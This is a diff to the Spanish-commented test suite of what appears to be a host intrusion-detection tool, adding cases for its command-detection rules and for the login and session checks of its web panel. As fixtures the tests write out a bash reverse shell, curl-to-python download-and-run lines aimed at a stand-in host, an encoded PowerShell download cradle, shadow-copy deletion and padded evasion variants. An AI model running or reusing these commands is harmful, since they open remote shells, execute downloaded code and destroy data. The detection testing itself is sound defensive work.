@@ -508,7 +508,7 @@ class NoiseTest(Base):
         for cmd, want in ((f"powershell -NoProfile -EncodedCommand {enc(quiet)}", {"PROC-007"}), (f"powershell -enc {enc('iex (New-Object Net.WebClient).DownloadString(1)')}", {"PROC-001", "PROC-002"}),
                           (f"powershell -enc {enc(quiet + '; vssadmin delete shadows /all')}", {"PROC-001", "PROC-023"}),
                           # Lo que no es solo una consulta conserva su nivel, aunque no use ninguna palabra conocida
-                          *((f"powershell -enc {enc(s)}", {"PROC-001"}) for s in (r"Remove-Item -Recurse C:\datos\proyectos", r"Get-ChildItem \\203.0.113.9\x", "Get-ChildItem C:\\a\nStart-Job C:\\a.ps1", r"Get-ChildItem $(C:\a.exe)", r"Get-ChildItem C:\a | C:\Users\a.exe")),
+                          *((f"powershell -enc {enc(s)}", {"PROC-001"}) for s in (r"Remove-Item -Recurse C:\datos\proyectos", r"Get-ChildItem \\203.0.113.9\x", "Get-ChildItem C:\\a\nStart-Job C:\\a.ps1", r"Get-ChildItem $(C:\a.exe)", r"Get-ChildItem C:\a | C:\Users\a.exe", "Get-Date.exe a", r"Test-Path\x.exe a", "Get-Date | Out-String.exe", "Get-Date-x -Format yyyy-MM-dd")),
                           (f"powershell -File a.ps1 -enc {enc(quiet)}", {"PROC-001"}), ("powershell -enc " + "QUJD" * 20, {"PROC-001"}), (f"powershell -enc {enc(quiet * 9)[:700]}", {"PROC-001"})):
             t = self.tracker()
             t.process({**NO_PROC, "name": "powershell.exe", "path": shell, "cmd": cmd, "owner": "usuario"}, 7)
@@ -534,9 +534,14 @@ class NoiseTest(Base):
         self.assertEqual([sh(c) for c in ("read < /dev/tcp/127.0.0.1/80", "curl -s https://x.example/a.json | python3 -m json.tool", "curl -s https://x.example/a.json | node -e 'let s=1'", "curl -s https://x.example/a | python3.12 -c 'import json'")], [set()] * 2 + [{"NIX-034"}] * 2)
         for cmd, key in (("bash -i >& /dev/tcp/127.0.0.1/80 0>&1", "NIX-001"), ("exec 5<>/dev/tcp/203.0.113.1/80", "NIX-001"), ("curl -s https://x.example/a | python3 -", "NIX-002"), ("curl -s https://x.example/a | python3", "NIX-002"),
                          ("curl -s https://x.example/a | python3 -c 'import sys;exec(sys.stdin.read())'", "NIX-002"), ("wget -qO- http://x.example/a | perl", "NIX-002"),
-                         ("curl -s https://x.example/a | python3 -m code", "NIX-002"), ("curl -s https://x.example/a | python3 -E", "NIX-002"), ("echo bHM= | base64 -d; base64 -d /tmp/x | sh", "NIX-005"), ("curl -s https://x.example/a | python3 -c 'import os,sys;" + " " * 200 + "os.system(sys.stdin.read())'", "NIX-002"),
+                         ("curl -s https://x.example/a | python3 -m code", "NIX-002"), ("curl -s https://x.example/a | python3 -E", "NIX-002"), ("echo bHM= | base64 -d; base64 -d /tmp/x | sh", "NIX-005"),
+                         ("base64" + " " * 99 + "-d /tmp/x |" + " " * 99 + "sudo" + " " * 99 + "sh", "NIX-005"), ("curl -s https://x.example/a | python3 -c '" + "#" * 5000 + "\nexec(1)'", "NIX-002"), ("curl -s https://x.example/a | python3 -c 'import os,sys;" + " " * 200 + "os.system(sys.stdin.read())'", "NIX-002"),
                          ("curl -s https://x.example/a | node -e 'require(\"child_process\")'", "NIX-002"), ("curl -s https://x.example/a | python3 -m json.tool; curl -s https://x.example/b | python3", "NIX-002")):
             self.assertIn(key, sh(cmd), cmd)
+
+    def test_copia_con_otro_nombre_y_relleno(self):
+        for gap in (" ", " " * 900):
+            self.assertIn("PROC-066", self.proc(r"C:\Windows\System32\cmd.exe", r"cmd /c copy C:\Windows\System32\cmd.exe" + gap + "C:\\Users\\" + "a" * 200 + ".exe"))
 
     def test_reglas_con_textos_enormes(self):
         for seed in ("openssl enc -d ", "copy ", "copy system32\\cmd.exe ", "wget x|node -e ", "base64 -d | ", "chmod +x "):
@@ -834,6 +839,8 @@ class ServerTest(unittest.TestCase):
                 self.assertEqual([call("/login", {"key": key}, far)[0], call("/login", {"key": key.upper()}, far, X_SOC="1")[0]], [403, 200])
                 self.assertTrue(all(x in cookies[-1] for x in ("HttpOnly", "Secure", "SameSite=Strict")))
                 session = {"Cookie": cookies[-1].split(";")[0]}
+                self.assertEqual(call("/api/state", base=far, **session)[0], 401)  # falta el segundo secreto
+                session["X_SOC_Page"] = json.loads(call("/login", {"key": key}, far, X_SOC="1")[1])["page"]
                 self.assertEqual([call("/api/respond", {"action": "terminar", "kind": "procs", "id": 1}, far, X_SOC="1", **session)[0], call("/api/restore", {"id": 1}, far, X_SOC="1", **session)[0],
                                   call("/api/policy", {"auto": {"mode": "real"}}, far, X_SOC="1", **session)[0]], [403, 403, 403])
                 self.assertEqual([call("/api/policy", {"notify": {"on": False}}, far, X_SOC="1", **session)[0], call("/api/notify/test", {}, far, X_SOC="1", **session)[0], call("/api/notify/test", {})[0]], [403, 403, 403])
@@ -876,6 +883,9 @@ class LockTest(unittest.TestCase):
                 cookie = cookie.split(";")[0]
                 # Las cookies no distinguen puertos: robada desde otro, no da datos ni permite cambiar nada
                 self.assertEqual([call("GET", p, Cookie=cookie)[0] for p in ("/", "/aprender", "/api/state", "/api/export")], [200, 200, 401, 401])
+                # La misma ruta escrita de otra forma tampoco
+                for p in ("http://127.0.0.1/api/state", "//x/api/state", "x:/api/state", "/api/state?a=/login", "http://127.0.0.1/api/export", "/no-existe"):
+                    self.assertEqual([call("GET", p, Host=f"127.0.0.1:{port}", Cookie=cookie)[0], call("GET", p, Host=f"127.0.0.1:{port}", Cookie=cookie, X_SOC_Page="x")[0]], [401, 401], p)
                 self.assertEqual([call("POST", p, {}, X_SOC="1", Cookie=cookie)[0] for p in ("/logout", "/api/alert", "/api/respond")], [401] * 3)
                 self.assertEqual([call("GET", "/api/state", Cookie=c, X_SOC_Page=p)[0] for c, p in ((cookie, page), (cookie, "x"), ("", page))], [200, 401, 401])
                 other = json.loads(call("POST", "/login", {"key": lock.key}, X_SOC="1")[2])["page"]  # entrar en la carretera no saca del panel
